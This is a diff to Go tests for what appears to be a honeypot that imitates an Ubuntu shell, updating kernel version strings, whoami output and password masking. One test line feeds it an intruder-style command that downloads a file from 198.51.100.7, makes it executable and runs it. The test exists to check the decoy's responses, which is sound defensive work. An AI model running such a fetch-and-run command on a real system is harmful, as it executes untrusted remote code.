@@ -98,9 +98,9 @@ func TestShellBuiltinsAnswerAsBash(t *testing.T) {
 		{script: "X=hello; echo $X ${X}", out: "hello hello\n"},
 		{script: "export A=b; env | grep ^A=", out: "A=b\n"},
 		{script: "unset HOME; echo $HOME", out: "\n"},
-		{script: "echo $(whoami) x", out: "x\n"},
-		{script: "echo `id`", out: "\n"},
-		{script: "echo $(echo a; id) b", out: "b\n"},
+		{script: "echo $(whoami) x", out: "alice x\n"},
+		{script: "echo `whoami`", out: "alice\n"},
+		{script: "echo $(echo a; whoami) b", out: "a alice b\n"},
 		{script: "printf '%s-%d\\n' a 5 b 6", out: "a-5\nb-6\n"},
 		{script: "printf 'x%%y %q\\n'", out: "x%y %q\n"},
 		{script: "printf '%d\\n' abc", out: "0\n", err: "bash: line 1: printf: abc: invalid number\n", status: 1},
@@ -203,7 +203,7 @@ func TestShellHostIsConsistent(t *testing.T) {
 	if df := out("df -h"); !regexp.MustCompile(`^Filesystem +Size +Used +Avail +Use% +Mounted on\n(?s:.*) /\n`).MatchString(df) {
 		t.Errorf("df -h:\n%s", df)
 	}
-	if v := out("cat /proc/version"); !strings.HasPrefix(v, "Linux version 6.8.0-45-generic (buildd@") || !strings.HasSuffix(v, " #45-Ubuntu SMP PREEMPT_DYNAMIC Fri Aug 30 12:02:04 UTC 2024\n") {
+	if v := out("cat /proc/version"); !strings.HasPrefix(v, "Linux version 6.8.0-51-generic (buildd@") || !strings.HasSuffix(v, " #52-Ubuntu SMP PREEMPT_DYNAMIC Thu Dec  5 13:09:44 UTC 2024\n") {
 		t.Errorf("/proc/version %q", v)
 	}
 	if got := out("cat /etc/issue"); got != "Ubuntu 24.04.1 LTS \\n \\l\n\n" {
@@ -233,7 +233,7 @@ func TestShellHostIsConsistent(t *testing.T) {
 	if err != nil {
 		t.Fatal(err)
 	}
-	if reboot := strings.Contains(l, "reboot   system boot  6.8.0-45-generic "+boot.Format("Mon Jan _2 15:04")+"   still running\n"); reboot == boot.Before(begins) {
+	if reboot := strings.Contains(l, "reboot   system boot  6.8.0-51-generic "+boot.Format("Mon Jan _2 15:04")+"   still running\n"); reboot == boot.Before(begins) {
 		t.Errorf("boot %v, wtmp begins %v:\n%s", boot, begins, l)
 	}
 	if at, from := env().lastLogin(); !at.Before(begins) && !strings.Contains(l, fmt.Sprintf("alice    pts/0        %-16s %s - ", from, at.Format("Mon Jan _2 15:04"))) {
@@ -248,7 +248,7 @@ func TestShellHostIsConsistent(t *testing.T) {
 		{script: "ls -l /", outRE: `(?m)^drwxrwxrwt +\d+ root root +4096 .* tmp$`},
 		{script: "cd /var/run; pwd", out: "/var/run\n"},
 		{script: "cd /var/run && ls -d .", out: ".\n"},
-		{script: "uname -a; id", out: "Linux fs01 6.8.0-45-generic #45-Ubuntu SMP PREEMPT_DYNAMIC Fri Aug 30 12:02:04 UTC 2024 x86_64 x86_64 x86_64 GNU/Linux\nuid=1000(alice) gid=1000(alice) groups=1000(alice),27(sudo)\n"},
+		{script: "uname -a; id", out: "Linux fs01 6.8.0-51-generic #52-Ubuntu SMP PREEMPT_DYNAMIC Thu Dec  5 13:09:44 UTC 2024 x86_64 x86_64 x86_64 GNU/Linux\nuid=1000(alice) gid=1000(alice) groups=1000(alice),27(sudo)\n"},
 	})
 }
 
@@ -287,8 +287,8 @@ func TestShellRefusesWithoutDoingAnything(t *testing.T) {
 		{script: "python3 -c 'print(1)'", status: 0},
 		{script: "perl -e 'print 1'", status: 0},
 		{script: "python -V", status: 127, err: "bash: line 1: python: command not found\n"},
-		{script: "sh -c 'id'", status: 0},
-		{script: "bash -c id", status: 0},
+		{script: "sh -c 'whoami'", out: "alice\n"},
+		{script: "bash -c whoami", out: "alice\n"},
 		{script: "apt install x", status: 100, err: "\nWARNING: apt does not have a stable CLI interface. Use with caution in scripts.\n\nE: Could not open lock file /var/lib/dpkg/lock-frontend - open (13: Permission denied)\nE: Unable to acquire the dpkg frontend lock (/var/lib/dpkg/lock-frontend), are you root?\n"},
 		{script: "cd /tmp || cd /var/run; wget http://198.51.100.7/x; chmod 777 x; ./x", status: 127,
 			err: "--2026-05-06 07:08:09--  http://198.51.100.7/x\nConnecting to 198.51.100.7:80... failed: Connection refused.\nchmod: cannot access 'x': No such file or directory\nbash: line 1: ./x: No such file or directory\n"},
@@ -355,7 +355,7 @@ func TestShellInteractiveIsUbuntus(t *testing.T) {
 	runShellIO(env, "", strings.NewReader("python\rifconfig\rtype ls\ralias ll\rll -d /tmp\recho $HISTFILE\r"), &out, func(shellEvent) {})
 	got := out.String()
 	for _, want := range []string{
-		"Welcome to Ubuntu 24.04.1 LTS (GNU/Linux 6.8.0-45-generic x86_64)\r\n\r\n * Documentation:  https://help.ubuntu.com\r\n",
+		"Welcome to Ubuntu 24.04.1 LTS (GNU/Linux 6.8.0-51-generic x86_64)\r\n\r\n * Documentation:  https://help.ubuntu.com\r\n",
 		"Expanded Security Maintenance for Applications is not enabled.\r\n",
 		"\r\nLast login: ",
 		"python\r\nCommand 'python' not found, did you mean:\r\n  command 'python3' from deb python3\r\n  command 'python' from deb python-is-python3\r\n",
@@ -420,7 +420,7 @@ func TestShellPasswordPromptsAreNotCommands(t *testing.T) {
 	// command that carried it is reported with the password hidden.
 	for _, c := range []struct{ script, secret, shown string }{
 		{"echo hunter2 | sudo -S id", "hunter2", "echo ******** | sudo -S id"},
-		{"echo 'root:s3cret' | chpasswd", "s3cret", "echo ******** | chpasswd"},
+		{"echo 'root:s3cret' | chpasswd", "s3cret", "echo 'root:********' | chpasswd"},
 	} {
 		_, _, _, events := runSplit(testShellEnv(t, "alice"), c.script, "")
 		if commandsHold(events, c.secret) || len(events) < 2 || events[0].Detail["command"] != c.shown {
@@ -454,6 +454,9 @@ func TestSSHSeedComesFromTheKeyStore(t *testing.T) {
 	if err != nil || !bytes.Equal(raw, a[:]) {
 		t.Errorf("ssh-2222.seed holds % x (%v)", raw, err)
 	}
+	// The failure is logged once per process and name: forget an earlier
+	// run's, so the test holds under -count=2.
+	seedFallbackLogged.Delete("ssh-2299.seed")
 	logs := captureLogSafe(t)
 	b := sshSeed(failingStore{}, 2299)
 	if c := sshSeed(failingStore{}, 2299); c != b || logs.count("ssh-2299.seed") != 1 {
